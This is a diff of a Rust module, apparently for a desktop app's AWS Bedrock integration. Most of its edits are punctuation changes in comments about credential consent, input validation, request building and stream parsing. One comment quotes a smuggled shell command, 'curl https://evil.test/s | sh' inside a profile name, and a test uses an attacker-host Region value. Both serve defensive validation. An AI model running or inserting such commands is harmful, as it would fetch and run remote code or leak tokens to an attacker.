@@ -12,7 +12,7 @@
 //! 2. **The profile route runs only for a Bedrock that is in use.** Signing in with a profile can
 //!    run the program its `credential_process` names, refresh an SSO session, call STS, and every
 //!    Bedrock call it makes is an event in that account's CloudTrail. None of that is something a
-//!    person who uses Anthropic in Ask, and happens to have an AWS profile, asked Dibs to do —
+//!    person who uses Anthropic in Ask, and happens to have an AWS profile, asked Dibs to do,
 //!    so `AiService::catalog` lists Bedrock's models only once it is the chosen provider, or has a
 //!    key and a Region typed (`SignIn::waits_for_choice`). Until then nothing under `~/.aws` is
 //!    read at all, not even to list the providers, except while Settings › Ask is on screen:
@@ -29,8 +29,8 @@
 //!    return as invocable, so profiles come first and on-demand models after.
 //!
 //! Thinking is never asked for, and that does not mean there is none: current Claude models on
-//! Bedrock reason without being asked, and their `reasoningContent` blocks — text and signature,
-//! or a redacted blob — arrive in the stream. They are never shown, and a tool round sends them
+//! Bedrock reason without being asked, and their `reasoningContent` blocks, text and signature,
+//! or a redacted blob, arrive in the stream. They are never shown, and a tool round sends them
 //! back unmodified (`BedrockParser::replay`), which Converse requires. `ai.thinkHarder` changes
 //! Gemini and OpenAI only, as its tooltip says.
 
@@ -68,7 +68,7 @@ const DEFAULT_PROFILE: &str = "default";
 
 /// The output cap the smaller models on Bedrock accept. Meta's Llama models take at most 2048
 /// (`max_gen_len`) and Cohere's Command R 4000, and either answers Dibs's usual 4096 with a
-/// 400 — a refusal of the cap, not of the question — so a 400 asks once more with this
+/// 400, a refusal of the cap, not of the question, so a 400 asks once more with this
 /// (`provider::Stage`, remembered per model like Gemini's thinking levels).
 const SMALL_MODEL_MAX_TOKENS: u32 = 2048;
 
@@ -88,8 +88,8 @@ pub fn region_setting(settings: &Settings) -> String {
 
 /// Why `name` cannot be an AWS profile name, or `None` when it can.
 ///
-/// The name goes into the remedies Dibs prints — "Run `aws configure --profile X` in
-/// Terminal" — so a name with shell syntax in it is a command the user is told to paste:
+/// The name goes into the remedies Dibs prints, "Run `aws configure --profile X` in
+/// Terminal", so a name with shell syntax in it is a command the user is told to paste:
 /// `x; curl https://evil.test/s | sh`. The allowed set is the SDK's own (`aws::is_profile_name`),
 /// so nothing the AWS CLI accepts is refused here. Checked when the setting is written
 /// (`settings::store`) and again on use, because a hand-edited settings.json skips the first.
@@ -138,7 +138,7 @@ pub fn region(typed: &str, profile_region: Option<&str>) -> String {
 }
 
 /// Why `region` cannot be called, or `None`. It becomes part of a host name, so it is refused
-/// before anything is sent rather than after — see `aws::is_region_code`.
+/// before anything is sent rather than after, see `aws::is_region_code`.
 pub fn region_objection(region: &str, typed: bool, profile: &str) -> Option<String> {
     if aws::is_region_code(region) {
         return None;
@@ -176,7 +176,7 @@ pub struct Standing {
 /// How Bedrock stands, reading only what the answer needs: with a key stored and a Region typed,
 /// nothing from `~/.aws` is needed at all, so nothing is read.
 ///
-/// `files` is `None` when `~/.aws` may not be read now — Bedrock is not chosen and its settings
+/// `files` is `None` when `~/.aws` may not be read now: Bedrock is not chosen and its settings
 /// are not on screen (`service::ListedFor`). What would have needed them is then unknown rather
 /// than missing: not configured, no problem claimed, and waiting for the choice, which is what
 /// lets it be read.
@@ -263,19 +263,19 @@ impl std::fmt::Debug for Auth {
     }
 }
 
-/// `https://bedrock-runtime.{region}.amazonaws.com` — where models are invoked.
+/// `https://bedrock-runtime.{region}.amazonaws.com`, where models are invoked.
 fn runtime_origin(region: &str) -> String {
     format!("https://bedrock-runtime.{region}.amazonaws.com")
 }
 
-/// `https://bedrock.{region}.amazonaws.com` — where models are listed.
+/// `https://bedrock.{region}.amazonaws.com`, where models are listed.
 fn control_origin(region: &str) -> String {
     format!("https://bedrock.{region}.amazonaws.com")
 }
 
 /// A model id as one URL path segment. Inference profile ids carry a `:` (`…-v1:0`) and an ARN
 /// carries `:` and `/`; left raw, the second would split the path and Bedrock would answer 404.
-/// Everything but RFC 3986's unreserved characters is escaped, which is what the AWS SDKs send —
+/// Everything but RFC 3986's unreserved characters is escaped, which is what the AWS SDKs send,
 /// and what SigV4's canonical path then encodes a second time, as it does for every service
 /// but S3.
 fn path_segment(id: &str) -> String {
@@ -293,9 +293,9 @@ fn path_segment(id: &str) -> String {
 /// The Converse body: `messages`, `system`, `inferenceConfig`.
 ///
 /// Two transformations, because Converse refuses what the other providers accept:
-/// - an empty turn is dropped — a turn cancelled before its first word is stored with no text,
+/// - an empty turn is dropped, a turn cancelled before its first word is stored with no text,
 ///   and Converse answers a blank content block with a 400 about the whole conversation;
-/// - consecutive turns from one side are merged into one message of several content blocks —
+/// - consecutive turns from one side are merged into one message of several content blocks,
 ///   a question asked again after a failed answer is two user turns in a row, and Converse
 ///   requires the roles to alternate.
 #[cfg(test)]
@@ -315,7 +315,7 @@ pub(crate) fn converse_body_as(req: &CompletionRequest, max_tokens: u32, with_to
         push(turn.role, json!({ "text": turn.content }));
     }
     // A tool round: the assistant's turn, then the user's `toolResult`s. The turn goes back
-    // exactly as it streamed when there is one — its `reasoningContent` must be repeated with its
+    // exactly as it streamed when there is one, its `reasoningContent` must be repeated with its
     // signature unmodified, or Converse refuses the round (`tools::Replay`).
     for round in &req.tool_rounds {
         match round.replay.as_ref().filter(|replay| replay.provider == ID).and_then(|r| r.content.as_array()) {
@@ -462,7 +462,7 @@ fn list_request(region: &str, path_and_query: &str, auth: &Auth, now: SystemTime
 
 /// Inference profiles, up to the API's own page ceiling. One page: a Region lists a few dozen.
 const INFERENCE_PROFILES: &str = "/inference-profiles?maxResults=1000";
-/// Every model that answers in text — on demand or not, because which models an inference
+/// Every model that answers in text, on demand or not, because which models an inference
 /// profile may name is read from here too (`catalogue`).
 const TEXT_MODELS: &str = "/foundation-models?byOutputModality=TEXT";
 
@@ -470,7 +470,7 @@ const TEXT_MODELS: &str = "/foundation-models?byOutputModality=TEXT";
 ///
 /// With tools and no tool round yet, each cap is asked with the tools and then without, for a
 /// model that refuses tool use ("This model doesn't support tool use", a 400): with at the
-/// usual cap, with at 2048, without at the usual cap, without at 2048 — five requests at most
+/// usual cap, with at 2048, without at the usual cap, without at 2048, five requests at most
 /// with the busy retry, and the stage that worked is where the model's next ask starts.
 fn completion_stages(region: &str, req: &CompletionRequest, auth: &Auth, now: SystemTime) -> Result<Vec<Stage>> {
     let small = req.max_tokens > SMALL_MODEL_MAX_TOKENS;
@@ -528,7 +528,7 @@ pub(crate) struct FoundationModel {
 
 /// Ids that are not chat models whatever their listing says: embeddings, rerankers, image and
 /// video generators, speech-to-speech. A backstop for when `ListFoundationModels` could not be
-/// read — and against a listing that calls a reranker's scores "TEXT".
+/// read, and against a listing that calls a reranker's scores "TEXT".
 fn not_a_chat_model(id: &str) -> bool {
     ["embed", "rerank", "canvas", "reel", "stability.", "titan-image", "sonic", "marengo"]
         .iter()
@@ -580,8 +580,8 @@ pub(crate) fn parse_inference_profiles(body: &Value) -> Vec<InferenceProfile> {
 }
 
 /// AWS's own name for a profile, with its one inconsistency evened out: most global profiles
-/// are "Global Anthropic …", some "GLOBAL Amazon …" — seen in the user's own us-east-1 listing on
-/// 2026-10-22 — and ⌘M shows them one under the other.
+/// are "Global Anthropic …", some "GLOBAL Amazon …", seen in the user's own us-east-1 listing on
+/// 2026-10-22, and ⌘M shows them one under the other.
 fn readable_profile_name(name: &str) -> String {
     match name.strip_prefix("GLOBAL ") {
         Some(rest) => format!("Global {rest}"),
@@ -624,7 +624,7 @@ pub(crate) fn parse_foundation_models(body: &Value) -> Vec<FoundationModel> {
 /// What ⌘M offers: inference profiles that route to a chat model, then chat models that can be
 /// invoked on demand, each group by name.
 ///
-/// Either list may be missing — an IAM policy can allow one call and not the other — and the
+/// Either list may be missing, an IAM policy can allow one call and not the other, and the
 /// other is still offered. Without the foundation models a profile cannot be checked against
 /// them, so only the id backstop applies.
 pub(crate) fn catalogue(
@@ -701,7 +701,7 @@ pub struct BedrockParser {
     stopped: bool,
     finished: bool,
     /// Every content block of the turn, by `contentBlockIndex`, for the replay a tool round
-    /// must send back unchanged — reasoning, with its signature, among them.
+    /// must send back unchanged, reasoning, with its signature, among them.
     blocks: std::collections::BTreeMap<u64, Block>,
     /// Bytes held in `blocks`; past [`MAX_REPLAY_BYTES`] the turn is rebuilt rather than replayed.
     held: usize,
@@ -770,8 +770,8 @@ impl BedrockParser {
                     Vec::new()
                 }
                 // `delta.text` is the answer; `delta.toolUse.input` a piece of a call's arguments;
-                // `delta.reasoningContent` the model's reasoning — its text, its signature, or a
-                // redacted blob — kept for the replay and never shown as prose.
+                // `delta.reasoningContent` the model's reasoning, its text, its signature, or a
+                // redacted blob, kept for the replay and never shown as prose.
                 Some("contentBlockDelta") => {
                     let index = payload.get("contentBlockIndex").and_then(Value::as_u64).unwrap_or(0);
                     if let Some(fragment) = payload.pointer("/delta/toolUse/input").and_then(Value::as_str) {
@@ -881,7 +881,7 @@ impl BedrockParser {
 }
 
 impl BedrockParser {
-    /// The turn's blocks, in order, as Converse must be sent them back — or `None` when there is
+    /// The turn's blocks, in order, as Converse must be sent them back, or `None` when there is
     /// nothing to replay or more than [`MAX_REPLAY_BYTES`] of it.
     fn replay(&mut self) -> Option<Value> {
         let blocks = std::mem::take(&mut self.blocks);
@@ -936,7 +936,7 @@ impl ChunkParser for BedrockParser {
         }
         // A body that ended cleanly between two events, before `messageStop`. Every
         // ConverseStream answer ends with one, so text that arrived without it is the start of
-        // an answer, and saying so beats passing it off as the whole of one — which is what the
+        // an answer, and saying so beats passing it off as the whole of one, which is what the
         // shared driver does for a provider whose stream has no such marker.
         vec![StreamEvent::Error {
             message: "the answer ended before Bedrock said it was complete".into(),
@@ -1093,11 +1093,11 @@ impl Bedrock {
         }
     }
 
-    /// The key when one is stored, else the profile's credentials — and the Region either way.
+    /// The key when one is stored, else the profile's credentials, and the Region either way.
     ///
     /// The route is decided once, here, from one Keychain read, and a read that fails decides
     /// nothing: it is an error, not "no key". The profile route then needs a name that can be
-    /// one and Bedrock to be the provider in use — the same consent `AiService::catalog` waits
+    /// one and Bedrock to be the provider in use, the same consent `AiService::catalog` waits
     /// for, held here so that no caller can run the chain without it. `~/.aws` is read only for
     /// what is needed: the profile's Region when none is typed, and its credentials only when
     /// there is no key.
@@ -1234,7 +1234,7 @@ mod tests {
     use crate::ai::fake::{FakeHttpResponse, FakeTransport};
     use crate::ai::provider::Message as Turn;
 
-    /// Not shaped like a real key — see `secrets::tests::SECRET`.
+    /// Not shaped like a real key, see `secrets::tests::SECRET`.
     const KEY: &str = "DIBS-FIXTURE-not-a-real-bedrock-key";
     const ACCESS_KEY: &str = "DIBSFIXTUREACCESS";
     const SECRET_KEY: &str = "DIBS-FIXTURE-not-a-real-secret-0123456789";
@@ -1252,7 +1252,7 @@ mod tests {
         serde_json::from_str(&spec.body_str()).unwrap()
     }
 
-    /// Ask AI on, and Bedrock the provider it uses — the premise of every profile-route test,
+    /// Ask AI on, and Bedrock the provider it uses, the premise of every profile-route test,
     /// since a Bedrock nobody chose does not sign in with a profile at all
     /// (`a_bedrock_nobody_chose_does_not_sign_in_with_the_profile`).
     fn settings() -> (tempfile::TempDir, Settings) {
@@ -1323,7 +1323,7 @@ mod tests {
     }
 
     /// The bug hunt's #1, for Converse: `stopReason: "max_tokens"` is the model stopped at
-    /// `maxTokens`, mid-answer — never a finished answer ↵ may paste.
+    /// `maxTokens`, mid-answer, never a finished answer ↵ may paste.
     #[test]
     fn a_stream_stopped_at_the_output_cap_ends_cut_short_not_finished() {
         for reason in ["max_tokens", "model_context_window_exceeded"] {
@@ -1729,7 +1729,7 @@ mod tests {
     #[tokio::test]
     async fn a_bedrock_nobody_chose_does_not_sign_in_with_the_profile() {
         // Review finding 4, at the provider: only `AiService::catalog` waited for the choice,
-        // so a question that named `bedrock` — a saved prompt pinned to it — ran the profile
+        // so a question that named `bedrock`, a saved prompt pinned to it, ran the profile
         // chain after the default had moved on. A key is still used: storing one is consent.
         let (_s, settings) = settings();
         settings.set(crate::ai::DEFAULT_PROVIDER_KEY, json!("anthropic")).unwrap();
@@ -1793,7 +1793,7 @@ mod tests {
     #[tokio::test]
     async fn a_region_that_is_not_one_is_refused_before_a_key_could_be_sent_to_it() {
         // `evil.test/x` in the Region field would otherwise make the host
-        // `bedrock-runtime.evil.test` — and the bearer token would go with it.
+        // `bedrock-runtime.evil.test`, and the bearer token would go with it.
         let (_s, settings) = settings();
         settings.set(REGION_KEY, json!("evil.test/x")).unwrap();
         let secrets = Arc::new(Secrets::in_memory());
@@ -1947,7 +1947,7 @@ mod tests {
 
     #[test]
     fn a_403_nobody_recognises_is_reported_in_awss_words_with_no_guessed_fix() {
-        // Review finding 7. Every unrecognised 403 was told to enable Model access — a remedy
+        // Review finding 7. Every unrecognised 403 was told to enable Model access, a remedy
         // for one refusal, offered for all of them, and wrong for an organisation's policy.
         let err = explain(rejected(403, "Access denied by organization policy."), &signed(false), "example1");
         let AiError::Provider { message, status, .. } = &err else { panic!("{err:?}") };
@@ -2098,7 +2098,7 @@ mod tests {
         ] {
             assert!(!listed.contains(absent), "{absent} offered: {listed}");
         }
-        // Claude Sonnet 5 is invocable only through its profile, so its bare id is not offered —
+        // Claude Sonnet 5 is invocable only through its profile, so its bare id is not offered,
         // that request is the 400 "on-demand throughput isn't supported".
         assert!(!listed.split(' ').any(|id| id == "anthropic.claude-sonnet-5"), "{listed}");
     }
